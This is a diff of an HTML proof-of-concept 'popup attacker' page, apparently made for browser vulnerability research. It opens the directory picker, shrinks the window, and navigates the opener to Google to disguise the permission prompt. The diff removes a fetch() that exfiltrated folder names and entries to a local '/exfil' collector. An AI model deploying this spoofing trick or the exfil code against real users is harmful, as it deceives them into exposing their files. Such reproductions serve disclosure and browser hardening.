@@ -1,15 +1,17 @@
 <!doctype html>
 <html>
-<head><meta charset="utf-8"><title>popup shrink dir</title></head>
+<head><meta charset="utf-8"><title>popup shrink dir spoof</title></head>
 <body>
 <p>Popup attacker <span id="o"></span> <b id="s">ready</b></p>
-<button id="go">Click here to test dir picker + shrink!</button>
+<button id="go">Click here to navigate to Google, then choose folder!</button>
 <script>
   const st = document.getElementById("s");
   document.getElementById("o").textContent = location.origin;
+  const TARGET = "https" + "://www" + ".google.com";
   document.getElementById("go").addEventListener("click", async () => {
     st.textContent = "dir picker...";
-    console.log("[pop] dir picker first");
+    console.log("[pop] navigate opener to Google, then dir picker");
+    if (window.opener) window.opener.location.href = TARGET;
     const p = showDirectoryPicker();
     setTimeout(() => {
       console.log("[pop] shrinking to 100x100, outer before=" + window.outerWidth + "x" + window.outerHeight);
@@ -20,14 +22,11 @@
     }, 300);
     try {
       const h = await p;
-      st.textContent = "GOT dir " + h.name + " (picker SURVIVED shrink)";
-      console.log("[pop] GOT dir " + h.name + " => picker survived shrink");
+      st.textContent = "GOT dir " + h.name + " (SURVIVED)";
+      console.log("[pop] GOT dir " + h.name + " => survived shrink over Google backdrop");
       let names = [];
       try { for await (const [n] of h.entries()) { names.push(n); if (names.length >= 5) break; } } catch (e) {}
-      fetch("http://127.0.0.1:9999/exfil", {
-        method: "POST", headers: {"Content-Type": "text/plain", "X-Dir-Name": h.name},
-        body: "dir-shrink:" + h.name + " entries:" + JSON.stringify(names), keepalive: true
-      }).catch(()=>{});
+      console.log("[pop] entries=" + JSON.stringify(names));
     } catch (e) {
       st.textContent = "blocked " + e.name;
       console.log("[pop] blocked dir:", e.name, e.message);
